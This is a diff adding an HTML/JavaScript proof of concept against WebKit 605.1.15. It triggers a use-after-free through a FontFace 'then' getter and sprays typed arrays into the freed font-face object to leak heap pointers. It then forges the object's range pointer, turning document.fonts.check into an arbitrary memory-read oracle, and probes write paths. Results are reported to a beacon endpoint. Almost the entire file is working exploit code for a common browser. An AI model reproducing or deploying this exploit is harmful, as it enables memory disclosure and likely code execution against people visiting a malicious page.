@@ -1,0 +1,419 @@
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p5-oracle-test</title></head>
+<body><pre id="out">p5: fonts.check oracle test (605.1.15)</pre>
+<script>
+'use strict';
+/*
+  p5-oracle-test: verify the decoded fonts.check oracle on WebKit 605.1.15
+  Recipe (bench-proven on 616.1.27, docs/SESSION_2026-11-18.md):
+    CSSFontFace +0x20 = m_ranges data pointer, +0x28 = count.
+    Forge +0x20=TARGET, count=1 -> check('1em fam', c) is true iff
+    from <= c <= to, where (from,to) = u32 pair at TARGET.
+  Walk targets (no self needed):
+    L1-0x10: hash table metadata {deletedCount, keyCount, mask, tableSize}
+    L1+8k  : buckets (engine pointers -> from > 0x10FFFF -> all-one polarity)
+    L2+0   : WeakPtrImpl {rc, flags}   L2+0xC: pointer high word (=0x10)
+  Expected metadata on a fresh 8-slot table: dc=0, kc=1, mask=7, size=8.
+*/
+
+var O = document.getElementById('out');
+function say(s) { try { O.textContent += '\n' + s; } catch (e) {} }
+function bk(tag, d) {
+  var m = 'P5-' + tag + (d !== undefined ? '-' + String(d).slice(0, 400) : '');
+  say(m);
+  try { new Image().src = '/beacon/' + encodeURIComponent(m) + '?t=' + Date.now(); } catch (e) {}
+}
+
+function le(v, o) { var x = 0n; for (var k = 7; k >= 0; k--) { var b = v[o + k]; if (b === undefined) return 0n; x = (x << 8n) | BigInt(b); } return x; }
+function put64(u, o, x) { if (o + 8 > u.length) return; for (var k = 0; k < 8; k++) u[o + k] = Number((x >> BigInt(8 * k)) & 0xFFn); }
+function hex(x) { return '0x' + x.toString(16); }
+
+var PROBE_C = [0, 1, 2, 7, 8, 15, 16, 0x41, 0x42, 0x43, 0xFF, 0x100, 0xFFF,
+  0x1000, 0x1001, 0x2000, 0x2001, 0x4000, 0x10FFFE, 0x10FFFF];
+
+var SIZE = 192, ASIZES = [64, 128, 256, 320], K = 256, fired = false, faces = null, bufs = [], L1 = 0n, L2 = 0n;
+
+function rawchk(fam) {
+  var s = '';
+  for (var i = 0; i < PROBE_C.length; i++) {
+    var r = null;
+    try { r = document.fonts.check('1em ' + fam, String.fromCodePoint(PROBE_C[i])); } catch (e) {}
+    s += (r === null) ? 'E' : (r ? 'T' : 'F');
+  }
+  return s;
+}
+
+function boundary(fam, wantTrue) {
+  // find smallest and largest c in [0,0x10FFFF] where check matches wantTrue
+  function m(c) { try { return document.fonts.check('1em ' + fam, String.fromCodePoint(c)); } catch (e) { return null; } }
+  var loF = -1, hiF = -1, lo = 0, hi = 0x10FFFF;
+  // smallest true
+  var a = 0, b = 0x10FFFF;
+  if (m(0) === wantTrue) loF = 0;
+  else {
+    while (a <= b) { var mid = (a + b) >> 1; var r = m(mid); if (r === null) break;
+      if (r === wantTrue) { b = mid - 1; } else { a = mid + 1; } }
+    loF = a; if (loF > 0x10FFFF) loF = -1;
+  }
+  // largest true
+  a = 0; b = 0x10FFFF;
+  if (m(0x10FFFF) === wantTrue) hiF = 0x10FFFF;
+  else {
+    while (a <= b) { var mid2 = (a + b) >> 1; var r2 = m(mid2); if (r2 === null) break;
+      if (r2 === wantTrue) { a = mid2 + 1; } else { b = mid2 - 1; } }
+    hiF = b; if (hiF < 0) hiF = -1;
+  }
+  return [loF, hiF];
+}
+
+function start() {
+  var vf;
+  try { vf = new FontFace('vf', 'local(Helvetica)', { unicodeRange: 'U+0041' }); } catch (e) { bk('NOVF'); return; }
+  try { document.fonts.add(vf); } catch (e) {}
+  try { void vf.loaded; } catch (e) {}
+  var fs = document.createElement('style');
+  fs.textContent = '@font-face{font-family:v1;src:local(Arial);unicode-range:U+0042;}';
+  document.head.appendChild(fs);
+
+  Object.defineProperty(FontFace.prototype, 'then', { configurable: true, get: function () {
+    if (fired) return undefined; fired = true;
+    try { fs.remove(); } catch (e) {}
+    try { document.fonts.delete(this); } catch (e) {}
+    try { document.body.offsetHeight; } catch (e) {}
+    window.__sp = [];
+    for (var k = 0; k < K; k++) {
+      var w = new Uint8Array(new ArrayBuffer((k % 5 === 0) ? SIZE : ASIZES[k % 4]));
+      w[0x82] = 3;
+      // v51: bytes 0-15 UNTOUCHED (preserve face's primary vtable at +0x00 / refcount at +0x08)
+      // SAFE-TAIL plants at +0x90: SAME pair in every buffer (pass-through detector)
+      w[0x90] = 0x10; w[0x91] = 0x20; w[0x92] = 0; w[0x93] = 0;
+      w[0x94] = 0x11; w[0x95] = 0x20; w[0x96] = 0; w[0x97] = 0;
+      w[0x28] = 1; w[0x2C] = 1;
+      window.__sp.push(w);
+    }
+    return undefined;
+  }, set: function () {} });
+
+  document.fonts.load('1em vf, v1', 'AB').then(function (f) {
+    faces = f;
+    bk('RES', 'n' + f.length);
+    setTimeout(phase, 100);
+  }, function (e) { bk('RJ', String(e && e.name)); });
+}
+
+function phase() {
+  for (var i = 0; i < window.__sp.length; i++) {
+    var a = le(window.__sp[i], 0x58), c = le(window.__sp[i], 0x68);
+    if (a > 0x1000000000n) { bufs.push(window.__sp[i]); if (L1 === 0n) { L1 = a; L2 = c; } }
+  }
+  bk('L1', hex(L1));
+  bk('L2', hex(L2));
+  bk('HITS', bufs.length);
+  if (bufs.length) {
+    var w0 = bufs[0], fd = [];
+    for (var of = 0; of <= 0xB8; of += 8) {
+      fd.push(('0' + of.toString(16)).slice(-2) + '=' + le(w0, of).toString(16));
+    }
+    bk('FDUMP', fd.join(','));
+    window.__orng = le(w0, 0x20);   // face's REAL m_ranges data ptr (real fontData!)
+    window.__ocnt = le(w0, 0x28);   // face's REAL range count
+    var res = [], hp = [], szn = ['40','80','100','140','c0'];
+    for (var ir2 = 0; ir2 < __sp.length; ir2++) {
+      var ur = __sp[ir2];
+      var cls = (ur.length === 192) ? 'c0' : szn[ASIZES.indexOf(ur.length)] || 'sz' + ur.length;
+      var cap = ur.length - 8;
+      for (var orf = 0x00; orf <= cap; orf += 8) {
+        if (orf === 0x28 || orf === 0x80 || orf === 0x90) continue;
+        var qr = le(ur, orf);
+        var hi = qr >> 32n;
+        if (qr <= 0x10000n || hi >= 0x2011n) continue;
+        if (hi === 0x10n) {
+          if (hp.length < 10) hp.push(cls + 'k' + ir2 + '+' + orf.toString(16) + '=' + hex(qr));
+        } else {
+          if (res.length < 10) res.push(cls + 'k' + ir2 + '+' + orf.toString(16) + '=' + hex(qr));
+        }
+      }
+    }
+    bk('RESIDUE', res.length + ':' + res.join(','));
+    bk('HPTRS', hp.length + ':' + hp.join(','));
+  }
+  if (!bufs.length) { bk('NOLEAK'); return; }
+
+  // v51 prep: stamp all buffers EXCEPT bufs[0] head (preserve face's vtable at +0x00)
+  for (var ip = 0; ip < __sp.length; ip++) {
+    var u0 = __sp[ip];
+    if (u0 !== bufs[0]) { put64(u0, 0, BigInt(ip + 0x100)); put64(u0, 4, 0x2010n); }
+    put64(u0, 0x08, L2);
+    u0[0x10] = 0;
+    u0[0x82] = 0;
+    put64(u0, 0x20, 0n);
+    u0[0x28] = 0;
+    u0[0x2C] = 0;
+  }
+  bk('PREP', 'all ' + __sp.length);
+
+  for (var i2 = 0; i2 < faces.length; i2++) { try { faces[i2].family = 'zz' + i2; } catch (e) {} }
+  setTimeout(function () {
+    for (var i3 = 0; i3 < faces.length; i3++) { try { document.fonts.add(faces[i3]); } catch (e) {} }
+    setTimeout(function () {
+      var FAMS = ['zz0', 'zz1', 'vf', 'v1'];
+      var PRE = {};
+      for (var q0 = 0; q0 < FAMS.length; q0++) { PRE[FAMS[q0]] = rawchk(FAMS[q0]); bk('PRE-' + FAMS[q0], PRE[FAMS[q0]]); }
+
+      function aimAt(addr) { for (var ib = 0; ib < bufs.length; ib++) put64(bufs[ib], 0x20, addr); }
+      function probeAll(tag) {
+        var out = [];
+        for (var q = 0; q < FAMS.length; q++) {
+          try {
+            var r = boundary(FAMS[q], true);
+            var toStr = (r[1] === 0x10FFFF) ? 'BIG' : String(r[1]);
+            out.push(FAMS[q] + '=' + r[0] + ',' + toStr);
+          } catch (e) { out.push(FAMS[q] + '=ERR'); }
+        }
+        bk(tag, out.join(' '));
+      }
+
+      // AIM-META to detect the oracle face (p690 layout: +0x20 data, +0x28 count)
+      aimAt(L1 - 0x10n);
+      for (var ib2 = 0; ib2 < bufs.length; ib2++) { bufs[ib2][0x28] = 1; bufs[ib2][0x2C] = 1; }
+      setTimeout(function () {
+        var oracle = null;
+        for (var q1 = 0; q1 < FAMS.length; q1++) {
+          var p = rawchk(FAMS[q1]);
+          bk('AIM-' + FAMS[q1], p);
+          if (oracle === null && p !== PRE[FAMS[q1]]) oracle = FAMS[q1];
+        }
+        bk('ORACLE', oracle || 'none');
+        if (!oracle) { bk('DONE', 'no oracle'); return; }
+
+        // CAL v30: sweep (D + adaptive U extensions) -> bridge scan over ALL M-hits
+        // current-gen head X: {from=0x100+ip, to=0x2010} -> read32fast(X) in [0x100,0x1FF]
+        // old-gen head: from=0x800000xx (negative int32) -> all covered -> idx=0 -> skip
+        // plant (+0x90): idx=0x2010 -> skip.  No (1,7) sig: bufs[0] is never primed.
+        function aim(x) { for (var ib = 0; ib < bufs.length; ib++) put64(bufs[ib], 0x20, x); }
+        function ck(c) { try { return document.fonts.check('1em ' + oracle, String.fromCodePoint(c)); } catch (e) { return null; } }
+        aim(L1);
+        var IMPL = le(bufs[0], 0x18);
+        bk('IMPL', hex(IMPL));
+        var freedFace = null;
+        try {
+          var oi = parseInt(String(oracle).slice(2), 10);
+          if (!isNaN(oi) && faces && faces[oi]) { freedFace = faces[oi]; bk('FFACE', oi + ''); }
+        } catch (e) {}
+        if (!freedFace) { bk('DONE', 'v30 no face obj'); return; }
+        for (var i = 0; i < __sp.length; i++) {
+          var u = __sp[i];
+          if (u === bufs[0]) continue;
+          u[0x10] = 0; u[0x11] = 0; u[0x12] = 0; u[0x13] = 0;
+          u[0x14] = 1; u[0x15] = 0; u[0x16] = 0; u[0x17] = 0;
+          u[0x18] = 7; u[0x19] = 0; u[0x1A] = 0; u[0x1B] = 0;
+          u[0x1C] = 8; u[0x1D] = 0; u[0x1E] = 0; u[0x1F] = 0;
+        }
+        bk('PRIMED', __sp.length + '');
+        var mHits = [], rHits = [];
+        var phases = [[L1 - 0x2B0000n, L1, 'D', false, 0n], [L1, L1 + 0x400000n, 'U', false, 0n]];
+        var EXT = 7, extN = 0, pi = 0;
+        function sweep() {
+          while (pi < phases.length && phases[pi][3]) pi++;
+          if (pi >= phases.length) {
+            for (var iz = 0; iz < bufs.length; iz++) put64(bufs[iz], 0x20, 0n);
+            bk('SWEEPDONE', mHits.length + '');
+            var rh = [];
+            for (var ir = 0; ir < rHits.length && ir < 4; ir++) rh.push(hex(rHits[ir]) + ':' + read32fast(rHits[ir]).toString(16));
+            bk('RHITS', rh.join(','));
+            aim(L1);
+            setTimeout(decodeHeader, 60); return; }
+          var ph = phases[pi], lo = ph[0], hi = ph[1], tag = ph[2];
+          var pos = (ph[4] === 0n) ? lo : ph[4];
+          var om = [], orr = [];
+          for (var j = 0; j < 2048 && pos < hi; j++, pos += 16n) {
+            aim(pos);
+            if (ck(0x2010) === false) {
+              if (ck(0x2012) === true) { om.push((pos - lo).toString(16)); mHits.push(pos); }
+              else {
+                orr.push((pos - lo).toString(16));
+                // v57: only REAL ranges (readable small from) are load-safe aims; decode 0 = ambiguous
+                if (rHits.length < 8) { var rv = read32fast(pos); if (rv >= 1n && rv <= 0x2011n) rHits.push(pos); }
+              }
+            }
+          }
+          ph[4] = pos;
+          if (om.length || orr.length) bk(tag + (pos - lo).toString(16), 'M' + om.join(',') + '|R' + orr.join(','));
+          if (pos >= hi) { ph[3] = true; pi++; setTimeout(sweep, 30); return; }
+          setTimeout(sweep, 5);
+        }
+        var IMPLHDR = {};
+        function read32(x) {
+          var aimset = function (v) { put64(bufs[0], 0x20, x); };
+          aimset();
+          var lo = 0, hi = 0x10FFFF, res = null;
+          while (lo <= hi) {
+            var mid = (lo + hi) >> 1;
+            var r = ck(mid);
+            if (r === null) return 0n;
+            if (r === false) { res = mid; hi = mid - 1; } else { lo = mid + 1; }
+          }
+          return res === null ? 0n : BigInt(res);
+        }
+        function read32fast(x) {
+          put64(bufs[0], 0x20, x);
+          var lo = 0, hi = 0x2011, res = null;
+          while (lo <= hi) {
+            var mid = (lo + hi) >> 1;
+            var r = ck(mid);
+            if (r === null) return 0n;
+            if (r === false) { res = mid; hi = mid - 1; } else { lo = mid + 1; }
+          }
+          return res === null ? 0n : BigInt(res);
+        }
+        function decodeHeader() {
+          var hdr = [];
+          for (var o = 0; o < 0xC0; o += 4) {
+            var v = read32(IMPL + BigInt(o));
+            hdr.push(v.toString(16));
+          }
+          bk('IMPLFULL', hdr.join(','));
+          IMPLHDR = hdr;
+          setTimeout(bridgeScan, 60);
+        }
+        var slots = [], sl = 0, seenX = {}, hist = {}, plants = 0;
+        function bridgeScan() {
+          function step() {
+            if (sl >= mHits.length) {
+              var top = Object.keys(hist).sort(function (a, b) { return hist[b] - hist[a]; }).slice(0, 8)
+                .map(function (k) { return k + 'x' + hist[k]; }).join(',');
+              bk('SLOTS', slots.length + ' plants=' + plants + ' hist=' + top + ':' + slots.slice(0, 12).map(function (s) { return s.x + '=' + s.i; }).join(','));
+              if (!slots.length) {
+                if (extN < EXT) {
+                  extN++;
+                  var base = L1 + BigInt(0x400000 * extN);
+                  phases.push([base, base + 0x400000n, 'U' + (extN + 1), false, 0n]);
+                  pi = 0; bk('EXTEND', 'up' + extN + ' to ' + hex(base));
+                  setTimeout(sweep, 30); return;
+                }
+                if (extN < EXT + 2) {
+                  extN++;
+                  var dn = extN - EXT;
+                  var dbase = L1 - 0x2B0000n - BigInt(0x400000 * dn);
+                  phases.push([dbase, dbase + 0x400000n, 'D' + dn, false, 0n]);
+                  pi = 0; bk('EXTEND', 'down' + dn + ' to ' + hex(dbase));
+                  setTimeout(sweep, 30); return;
+                }
+                bk('DONE', 'v30 no bridge slot'); return;
+              }
+              setTimeout(fdTest, 60); return;
+            }
+            var batch = Math.min(sl + 256, mHits.length);
+            for (; sl < batch; sl++) {
+              var X = mHits[sl];
+              if (X % 16n !== 0n) continue;
+              var cands = [X];
+              var r0 = Number(read32fast(X));
+              if (r0 >= 0x10 && r0 <= 0x2011) { hist[r0] = (hist[r0] || 0) + 1; }
+              if (r0 === 0x2010) { plants++; cands.push(X - 0x90n); }
+              for (var ci = 0; ci < cands.length; ci++) {
+                var Y = cands[ci];
+                var idx = (ci === 0) ? r0 : Number(read32fast(Y));
+                if (idx >= 0x100 && idx <= 0x1FF) {
+                  var kg = idx - 0x100;
+                  var sx = Y.toString(16);
+                  if (__sp[kg] && __sp[kg][4] === 0x10 && __sp[kg][5] === 0x20 && !seenX[sx]) {
+                    seenX[sx] = 1; slots.push({ x: sx, i: idx });
+                    bk('HIT', sx + '=k' + kg + (ci ? ' plant' : ''));
+                  }
+                }
+              }
+            }
+            bk('BS' + sl, slots.length + '');
+            setTimeout(step, 8);
+          }
+          setTimeout(step, 40);
+        }
+        var fi = 0;
+        // v52: fontData write-path experiment (forge is blocked on an unreadable vtable)
+        var fdDone = false, fdAim = null;
+        function snapAll() {
+          var sn = {};
+          for (var i5 = 0; i5 < __sp.length; i5++) {
+            var u5 = __sp[i5];
+            for (var o5 = 0x00; o5 <= u5.length - 8; o5 += 8) {
+              var q5 = 0n; for (var k5 = 0; k5 < 8; k5++) q5 |= BigInt(u5[o5 + k5]) << BigInt(8 * k5);
+              if ((q5 >> 32n) === 0x10n) sn[i5 + '.' + o5.toString(16)] = hex(q5);
+            }
+          }
+          return sn;
+        }
+        function diffWrites(sn, tag) {
+          var nw = [];
+          for (var i3 = 0; i3 < __sp.length; i3++) {
+            var u3 = __sp[i3];
+            for (var o = 0x00; o <= u3.length - 8; o += 8) {
+              var q = 0n; for (var k2 = 0; k2 < 8; k2++) q |= BigInt(u3[o + k2]) << BigInt(8 * k2);
+              if ((q >> 32n) !== 0x10n) continue;
+              var key = i3 + '.' + o.toString(16);
+              if (sn[key] === hex(q)) continue;
+              var dup = false;
+              for (var w2 = 0; w2 < nw.length; w2++) if (nw[w2].indexOf(key + '=') === 0) { dup = true; break; }
+              if (!dup) nw.push(key + '=' + hex(q));
+            }
+          }
+          bk('WRITES-' + tag, nw.length + ':' + nw.slice(0, 20).join(','));
+          return nw;
+        }
+        function faceFields(tag) {
+          var w0 = bufs[0], fd = [];
+          for (var of = 0x20; of <= 0x60; of += 8) fd.push(('0' + of.toString(16)).slice(-2) + '=' + le(w0, of).toString(16));
+          bk('FACE-' + tag, fd.join(','));
+        }
+        function fdTest() {
+          if (!slots.length) { bk('DONE', 'v53 no slots'); return; }
+          var s0 = slots[0];
+          var X0 = BigInt('0x' + s0.x), bu = __sp[s0.i - 0x100];
+          // v53: aim at a REAL engine RangeData (R-hit) -> real fontData, load-safe
+          fdAim = rHits.length ? rHits[0] : null;
+          if (!fdAim) { bk('DONE', 'v57 no real-range aim (skip load test)'); return; }
+          bk('FDTEST', 'aim=' + hex(fdAim) + ' from=real');
+          put64(bufs[0], 0x20, fdAim);
+          put64(bufs[0], 0x28, 1n);
+          faceFields('pre');
+          // A) load trigger: engine resolves the oracle face -> may replace/append ranges
+          var sn1 = snapAll();
+          bk('FDLOAD-pre', '');
+          try { document.fonts.load('1em zz0', 'A').then(function () {
+            faceFields('post-load');
+            var nw = diffWrites(sn1, 'load');
+            setTimeout(function () { fdGlyph(sn1, nw); }, 60);
+          }, function (e) { bk('FDLOAD-rej', String(e && e.name)); fdGlyph(sn1, []); }); } catch (e) { bk('FDLOAD-err', String(e && e.name)); fdGlyph(sn1, []); }
+        }
+        function fdGlyph(sn1, loadW) {
+          // B) glyph trigger: render text with the oracle family -> engine resolves glyph via aimed range/fontData
+          try {
+            var sp = document.createElement('span');
+            sp.style.fontFamily = 'zz0';
+            sp.textContent = 'A';
+            sp.style.fontSize = '48px';
+            document.body.appendChild(sp);
+          } catch (e) { bk('FDGLYPH-err', String(e && e.name)); }
+          bk('FDGLYPH-pre', '');
+          setTimeout(function () {
+            try { document.body.offsetHeight; } catch (e) {}
+            setTimeout(function () {
+              // re-aim (the load may have replaced the ranges)
+              put64(bufs[0], 0x20, fdAim);
+              put64(bufs[0], 0x28, 1n);
+              faceFields('pre-glyph');
+              var nw2 = diffWrites(sn1, 'glyph');
+              bk('DONE', loadW.length ? 'v53 load-writes ' + loadW.length : (nw2.length ? 'v53 glyph-writes ' + nw2.length : 'v53 no writes'));
+            }, 120);
+          }, 120);
+        }
+        var sp2 = null;
+setTimeout(sweep, 40);      }, 60);
+    }, 60);
+  }, 60);
+}
+</script>
+<script>
+if (document.readyState === 'complete') start();
+else addEventListener('load', function () { setTimeout(start, 10); });
+</script>
+</body></html>
